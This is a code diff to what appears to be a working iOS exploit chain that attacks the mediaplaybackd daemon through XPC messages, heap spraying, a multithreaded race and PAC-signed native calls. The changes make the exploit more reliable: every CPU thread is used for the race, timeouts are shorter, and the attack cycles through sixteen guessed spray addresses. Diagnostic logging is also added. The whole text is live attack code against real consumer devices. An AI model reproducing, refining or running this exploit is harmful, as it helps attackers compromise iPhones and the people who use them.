@@ -6594,8 +6594,8 @@
     let modified_buffer = calloc(1n, buffer_size);
     uwrite8(modified_buffer, 0x41);
     uwrite64(modified_buffer + 1n, 0xbabababababababan);
-    let n_of_current_exp_write_threads = 1n;
     let n_of_exp_write_threads = get_ncpu();
+    let n_of_current_exp_write_threads = n_of_exp_write_threads; // Use ALL threads for max window
     let exp_write_threads = [];
     LOG(`Using ${n_of_exp_write_threads} EXP target threads for this configuration.`);
     for (let i = 0n; i < n_of_exp_write_threads; i++) {
@@ -6628,14 +6628,23 @@
       let mach_msg_rcv_size = xpc_msg_size + PAGE_SIZE;
       let mach_msg_rcv_name = connection["reply_port"];
       spray_guess_address(spray_memory_object, surface);
-      uwrite64(modified_buffer + 1n + 8n, guess_address + 0x110n);
-      let n_of_max_exp_attempts = 32768n;
+      let attempts_per_addr = 512n;
+      let n_of_max_exp_attempts = BigInt(guess_address_candidates.length) * attempts_per_addr;
       let yield_threshold = 512n;
+      let current_addr_idx = 0n;
       let diag_success = 0n, diag_timeout = 0n, diag_error = 0n;
       let diag_last = Date.now();
       for (let exp_attempt = 0n; exp_attempt < n_of_max_exp_attempts; exp_attempt++) {
+        // Rotate guess_address every attempts_per_addr tries
+        let new_addr_idx = exp_attempt / attempts_per_addr;
+        if (new_addr_idx != current_addr_idx) {
+          current_addr_idx = new_addr_idx;
+          guess_address = guess_address_candidates[Number(current_addr_idx)];
+          uwrite64(modified_buffer + 1n + 8n, guess_address + 0x110n);
+          LOG(`[DIAG] Switching to guess_address candidate #${current_addr_idx}: 0x${guess_address.toString(16)}`);
+        }
         thread_group_unlock(exp_write_threads, n_of_current_exp_write_threads);
-        kr = mach_msg(xpc_msg, mach_msg_option, mach_msg_send_size, 0n, 0n, 15n, MACH_PORT_NULL);
+        kr = mach_msg(xpc_msg, mach_msg_option, mach_msg_send_size, 0n, 0n, 5n, MACH_PORT_NULL);
         if (kr != MACH_SEND_TIMED_OUT) {
           if (kr != KERN_SUCCESS) {
             diag_error++;
@@ -6656,6 +6665,10 @@
               thread_group_unlock(exp_write_threads, _ti);
             }
           }
+          // DIAG: log every 1000th attempt to track progress
+          if (exp_attempt != 0n && exp_attempt % 1000n == 0n) {
+            LOG(`[DIAG] exp_attempt=${exp_attempt}, kr=0x${kr.toString(16)}, n_threads=${n_of_current_exp_write_threads}`);
+          }
           if (exp_attempt > n_of_max_exp_attempts - 32n) {
             LOG(`too many attempts, exp_attempt: ${exp_attempt}...`);
             thread_group_lock(exp_write_threads, n_of_current_exp_write_threads);
@@ -6670,9 +6683,9 @@
         }
         diag_timeout++;
         thread_group_lock(exp_write_threads, n_of_current_exp_write_threads);
-        LOG(`[DIAG] race: TIMEOUT #${exp_attempt} (ok=${diag_success} to=${diag_timeout} err=${diag_error})`);
+        LOG(`[DIAG] race: TIMEOUT #${exp_attempt} (ok=${diag_success} to=${diag_timeout} err=${diag_error}) guess=0x${guess_address.toString(16)}`);
         LOG(`Likely successful EXP bypass attempt (#${exp_attempt}), checking...`);
-        kr = mach_msg(test_msg.msg, MACH_SEND_MSG | MACH_SEND_TIMEOUT | MACH_RCV_MSG | MACH_RCV_TIMEOUT, test_msg.msg_size, test_msg.msg_size + PAGE_SIZE, connection["reply_port"], 15n, MACH_PORT_NULL);
+        kr = mach_msg(test_msg.msg, MACH_SEND_MSG | MACH_SEND_TIMEOUT | MACH_RCV_MSG | MACH_RCV_TIMEOUT, test_msg.msg_size, test_msg.msg_size + PAGE_SIZE, connection["reply_port"], 5n, MACH_PORT_NULL);
         if (kr != MACH_SEND_TIMED_OUT) {
           LOG("[x] Error: Daemon likely crashed, retrying...");
           break;
@@ -6953,7 +6966,27 @@
   function reset_nativefcall(surface, x0_remote) {
     uwrite64(surface_address, pacia(self_loop, 0n));
   }
-  const guess_address = 0x122604000n;
+  // Multiple candidate addresses for spray landing in mediaplaybackd
+  // The remote process may map spray at different addresses depending on iOS version
+  const guess_address_candidates = [
+    0x122604000n,  // original hardcoded address
+    0x100000000n,  // 4GB boundary
+    0x140000000n,  // 5GB boundary
+    0x180000000n,  // 6GB boundary
+    0x1c0000000n,  // 7GB boundary
+    0x200000000n,  // 8GB boundary
+    0x110000000n,
+    0x130000000n,
+    0x150000000n,
+    0x160000000n,
+    0x170000000n,
+    0x190000000n,
+    0x1a0000000n,
+    0x1b0000000n,
+    0x1d0000000n,
+    0x1e0000000n,
+  ];
+  let guess_address = guess_address_candidates[0];
   let nativefcall_remote = 0n;
   const spray_sz = 1024n * 1024n * 1024n / 4n - PAGE_SIZE;
   function setup_guess_address(surface) {
@@ -6977,6 +7010,7 @@
     }
     LOG(`malloc_zones: ${malloc_zones.hex()}`);
     LOG(`nano_zone_ptr: ${nano_zone_ptr.hex()}`);
+    LOG(`[DIAG] setup_guess_address: spray at 0x${spray_address.toString(16)}, guess_address_local=0x${guess_address_local.toString(16)}`);
     let fake_obj_0 = guess_address_local;
     let fake_obj_1 = guess_address_local + 0x100n;
     let fake_malloc_zones = guess_address_local + 0x200n;
@@ -7066,6 +7100,7 @@
     xpc_dictionary_set_uint64(msg, get_cstring("MemoryOriginServerToken"), 0x4242424243434343n);
     let ddata = dispatch_data_create(spray_address, spray_sz, 0n, block_impl);
     let data = xpc_data_create_with_dispatch_data(ddata);
+    let n_spray_entries = 2n;
     if (wc_strcmp(device_machine, wc_get_cstring("iPhone12,8")) == 0n || wc_strcmp(device_machine, wc_get_cstring("iPhone11,8")) == 0n) {
       xpc_dictionary_set_value(msg, get_cstring("spray"), data);
       xpc_dictionary_set_value(msg, get_cstring("spray2"), data);
@@ -7074,7 +7109,9 @@
       xpc_dictionary_set_value(msg, get_cstring("spray2"), data);
       xpc_dictionary_set_value(msg, get_cstring("spray3"), data);
       xpc_dictionary_set_value(msg, get_cstring("spray4"), data);
+      n_spray_entries = 4n;
     }
+    LOG(`[DIAG] spray_guess_address: spray_sz=0x${spray_sz.toString(16)}, n_entries=${n_spray_entries}, local_map=0x${spray_address.toString(16)}`);
     xpc_release(data);
     LOG(`Sending message...`);
     xpc_connection_send_message_with_reply(conn, msg, NULL, block_impl);
